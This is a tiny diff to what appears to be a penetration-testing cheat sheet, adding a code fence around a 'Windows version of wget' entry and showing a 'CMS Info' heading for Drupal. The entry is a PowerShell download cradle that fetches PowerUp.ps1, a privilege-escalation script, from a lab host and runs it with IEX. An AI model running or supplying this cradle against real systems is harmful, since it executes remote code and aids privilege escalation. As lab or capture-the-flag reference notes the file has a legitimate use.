@@ -1,6 +1,7 @@
 __Windows MISC__
+```sh
 Windows version of wget ex: echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-
+```
 __CMS Info__
 ```sh
 Drupal
